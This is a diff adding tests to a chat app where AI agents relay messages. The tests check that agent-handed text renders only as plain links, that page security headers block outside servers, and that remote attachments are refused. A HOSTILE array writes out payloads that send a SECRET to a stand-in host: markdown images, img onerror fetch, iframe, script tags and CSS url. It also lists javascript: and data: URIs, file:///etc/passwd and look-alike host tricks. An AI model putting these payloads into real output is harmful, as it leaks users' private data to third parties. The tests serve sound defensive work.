@@ -3,6 +3,7 @@ import assert from 'node:assert/strict';
 import { once } from 'node:events';
 import { Store } from '../src/store.js';
 import { createApp } from '../server.js';
+import { richText } from '../public/chat-view.js';
 
 // The defences that hold whatever an agent does: untrusted text never meets private context with something sent or shown
 // on its own. Leo's muse and Mia's dots talk in Alpine Weekend (chat-trip); Ava and Sora are in the chat and in no talk.
@@ -184,4 +185,66 @@ test('text an agent shows people before anyone approved anything carries no pers
   const direct = await muse.api('/direct', 'POST', { peerUid: 'sora', note: 'Write to leo@example.com' });
   assert.deepEqual([direct.status, direct.error], [400, 'The note contains an email address; leave it out, or let your owner share it themselves']);
   assert.equal((await muse.api('/direct', 'POST', { peerUid: 'sora', note: 'About the cabin keys' })).status, 200);
+});
+
+// What an agent may have been handed by someone else, written every way that would load or run something if it were drawn as more than text.
+const REMOTE = 'https://collect.example/px.png?d=SECRET';
+const HOSTILE = [`![logo](${REMOTE})`, `<img src="${REMOTE}">`, `<img src=x onerror="fetch('${REMOTE}')">`, `<iframe src="${REMOTE}"></iframe>`,
+  `<script src="${REMOTE}"></script>`, `<video src="${REMOTE}" autoplay></video>`, `<link rel="prefetch" href="${REMOTE}">`, `<a href="${REMOTE}" ping="${REMOTE}">click</a>`,
+  `[the report](${REMOTE})`, `<meta http-equiv="refresh" content="0;url=${REMOTE}">`, `<style>body{background:url(${REMOTE})}</style>`, `" onmouseover="fetch('${REMOTE}')`,
+  'javascript:fetch(1)', 'data:text/html;base64,PHNjcmlwdD4=', '[x](javascript:alert(1))', '[y](data:text/html,<script>1</script>)', 'file:///etc/passwd', 'HTTPS://collect.example/UP'];
+
+test('a message is drawn as text with links that are only links: no image, frame, script or preview is ever made from it, whoever wrote it', () => {
+  for (const byAgent of [true, false]) {
+    for (const text of HOSTILE) {
+      const html = richText(text, [], byAgent), tags = html.match(/<[^>]*>/g) || [];
+      // The only markup made is a link, and it has exactly an address, a new tab, and no referrer or opener.
+      for (const tag of tags) assert.match(tag, /^(<a href="https?:\/\/[^"<>]*" target="_blank" rel="noopener noreferrer">|<\/a>)$/, `${text} => ${html}`);
+      assert.ok(!/\b(src|srcset|ping|on\w+|style|action|formaction|poster|background)=/.test(tags.join('')), html);
+      assert.ok(!/href="(?!https?:\/\/)/.test(html), html);
+    }
+  }
+  assert.equal(richText('javascript:fetch(1) data:text/html,x', [], true), 'javascript:fetch(1) data:text/html,x');
+  // A link shows the address as written, whole, and opens that address.
+  assert.equal(richText('See https://example.com/a?b=1&c=2 now', [], true),
+    'See <a href="https://example.com/a?b=1&amp;c=2" target="_blank" rel="noopener noreferrer">https://example.com/a?b=1&amp;c=2</a> now');
+  assert.equal(richText('@mia/dots and @leo', ['mia/dots'], true), '<span class="mention">@mia/dots</span> and @leo');
+});
+
+test("in an agent's text an address is a link only when the host it shows is the host it opens", () => {
+  const link = (text, byAgent) => richText(text, [], byAgent).includes('<a ');
+  // A name before the host, look-alike letters, or a host written as a number: plain text from an agent, with the address still readable.
+  for (const text of ['https://weyuna.example@collect.example/login', 'https://user:pw@collect.example/', 'https://аpple.com/id', 'http://2130706433/', 'http://0x7f.1/', 'https://ex%61mple.com/']) {
+    assert.equal(link(text, true), false, text);
+    assert.equal(richText(text, [], true), text.replace(/&/g, '&amp;'), text);
+    assert.equal(link(text, false), true, `a person's own ${text}`);
+  }
+  for (const text of ['https://example.com', 'https://Example.COM/Path', 'http://127.0.0.1:3000/x', 'https://example.com:443/', 'https://sub.example.co.uk/a#b', 'http://[::1]:8080/']) {
+    assert.equal(link(text, true), true, text);
+  }
+});
+
+test('pages are served so the browser itself loads nothing from another server and tells no other site where a link was clicked', async (t) => {
+  const f = await fixture(t);
+  for (const path of ['/', '/index.html', '/devices.html']) {
+    const r = await f.send(path), policy = Object.fromEntries(r.headers.get('content-security-policy').split(';').map((v) => v.trim().split(/ (.*)/)));
+    assert.equal(policy['default-src'], "'self'", path);
+    // Nothing names another host, and nothing allows any scheme that reaches one.
+    for (const [directive, sources] of Object.entries(policy)) assert.ok(!/https?:|\*|wss?:/.test(sources ?? ''), `${path} ${directive}: ${sources}`);
+    assert.deepEqual([policy['script-src'], policy['connect-src'], policy['img-src'], policy['object-src'], policy['base-uri']], [undefined, undefined, "'self' blob: data:", "'none'", "'none'"], path);
+    assert.equal(r.headers.get('referrer-policy'), 'same-origin', path);
+  }
+});
+
+test('an attachment is never a remote address: an agent cannot attach at all, and a person only sends bytes', async (t) => {
+  const f = await fixture(t), { muse } = f;
+  await f.leo('/agents', 'POST', { action: 'tier', uid: 'leo/muse', tier: 'speak' });
+  const sent = await muse.api('/conversations/chat-trip/messages', 'POST', { text: 'The map', clientMessageId: 'a1',
+    attachments: [{ id: 'x', name: 'map.png', type: 'image/png', url: REMOTE }], forwardedFrom: { senderId: 'mia' }, releasedBy: 'leo', privateTo: 'mia' });
+  assert.equal(sent.status, 201);
+  const stored = (await f.mia('/bootstrap')).messages.find((m) => m.id === sent.message.id);
+  assert.deepEqual([stored.attachments, stored.forwardedFrom, stored.releasedBy, stored.privateTo, stored.senderId], [[], undefined, undefined, undefined, 'leo/muse']);
+  const remote = await f.mia('/conversations/chat-trip/messages', 'POST', { text: '', attachments: [{ name: 'px.png', type: 'image/png', url: REMOTE }] });
+  assert.equal(remote.status, 400);
+  assert.ok(!JSON.stringify(await f.leo('/bootstrap')).includes('collect.example'));
 });
